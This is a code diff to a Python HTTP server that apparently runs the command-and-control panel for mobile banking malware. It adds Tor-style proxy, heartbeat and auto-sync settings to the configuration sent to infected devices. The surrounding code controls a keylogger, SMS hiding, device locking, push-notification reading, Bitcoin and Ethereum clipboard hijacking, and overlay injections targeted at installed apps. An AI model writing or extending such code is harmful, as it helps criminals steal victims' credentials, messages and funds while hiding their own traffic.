@@ -54,6 +54,11 @@ _CONFIG = {
     "clipperEth": "",
     "clipperBtc": "",
     "clipperEnabled": "1",
+    "transportMode": "normal",
+    "proxyHost": "127.0.0.1",
+    "proxyPort": "9050",
+    "heartbeatSec": "15",
+    "autoSync": "1",
     "arrayUrl": [],
 }
 
@@ -752,6 +757,11 @@ class EndpointHandler(BaseHTTPRequestHandler):
                                 "clipperEth": _CONFIG.get("clipperEth", ""),
                                 "clipperBtc": _CONFIG.get("clipperBtc", ""),
                                 "clipperEnabled": _CONFIG.get("clipperEnabled", "1"),
+                                "transportMode": _CONFIG.get("transportMode", "normal"),
+                                "proxyHost": _CONFIG.get("proxyHost", "127.0.0.1"),
+                                "proxyPort": _CONFIG.get("proxyPort", "9050"),
+                                "heartbeatSec": _CONFIG.get("heartbeatSec", "15"),
+                                "autoSync": _CONFIG.get("autoSync", "1"),
                             })
                     _, active_inj = _match_injections_for_apps(_load_datasets(uid).get("apps", []))
                     resp_obj = {"settings": settings_json, "activeInjection": active_inj, "commands": commands_json}
@@ -872,7 +882,7 @@ class EndpointHandler(BaseHTTPRequestHandler):
                 with _LOCK:
                     _CONFIG["aes_key"] = new_key
                     _CONFIG["aes_iv"] = new_iv
-                    for field in ("policy_push", "lockDevice", "offSound", "keylogger", "hideSMS", "clearPush", "readPush", "clipperEth", "clipperBtc", "clipperEnabled"):
+                    for field in ("policy_push", "lockDevice", "offSound", "keylogger", "hideSMS", "clearPush", "readPush", "clipperEth", "clipperBtc", "clipperEnabled", "transportMode", "proxyHost", "proxyPort", "heartbeatSec", "autoSync"):
                         if field in req_obj:
                             _CONFIG[field] = req_obj[field]
                     if isinstance(req_obj.get("arrayUrl"), list):
